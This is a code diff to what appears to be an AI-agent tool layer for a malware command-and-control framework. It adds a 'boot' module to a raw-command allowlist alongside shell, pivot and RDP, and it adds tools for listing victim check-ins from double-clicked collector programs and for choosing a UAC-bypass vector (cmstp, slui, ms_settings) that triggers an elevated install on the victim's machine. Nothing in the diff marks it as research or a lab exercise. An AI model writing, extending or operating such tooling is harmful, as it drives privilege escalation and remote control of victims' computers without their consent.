@@ -586,7 +586,8 @@ def t_file_download(remote_path: str, local_path: str):
 
 # ── Raw (allowlisted) ────────────────────────────────────────────────
 
-RAW_ALLOWED = {"ssh", "rdp", "registry", "activity", "notify", "shell", "pivot", "recon"}
+RAW_ALLOWED = {"ssh", "rdp", "registry", "activity", "notify", "shell",
+               "pivot", "recon", "boot"}
 
 
 @tool("raw", "Send any module/action payload verbatim (allowlisted modules only).",
@@ -644,6 +645,29 @@ def t_choose_uac_vector(refresh: bool = True, facts: dict | None = None):
                 "message": "no cached recon facts; call recon_target first "
                            "or pass facts= explicitly"}
     return _uvm.assess(facts)
+
+
+@tool("victim_checkins", "List pending victim boot check-ins awaiting a vector "
+      "decision (double-clicked collectors that are inside the decision "
+      "window). Non-destructive — check this when a victim_checkin event "
+      "arrived or you joined mid-window.", {})
+def t_victim_checkins():
+    return _send("boot", {"action": "pending"})
+
+
+@tool("victim_decision", "Answer a pending victim_checkin: choose the UAC "
+      "vector the victim's collector exe must install. The decision MUST "
+      "reach the server inside the check-in window (default 20 s) — if "
+      "nobody answers, the attacker-host matrix auto-decides. vector: "
+      "cmstp|slui|ms_settings|direct|none (none = abort install silently). "
+      "Lead with choose_uac_vector's verdict unless the human overrides it. "
+      "Triggers an ELEVATED INSTALL on the victim machine — destructive.",
+      {"victim_id": "int (from the victim_checkin event)",
+       "vector": "cmstp | slui | ms_settings | direct | none | auto"},
+      destructive=True)
+def t_victim_decision(victim_id: int, vector: str):
+    return _send("boot", {"action": "decide", "victim_id": victim_id,
+                          "vector": vector})
 
 
 def _local_standalone() -> str:
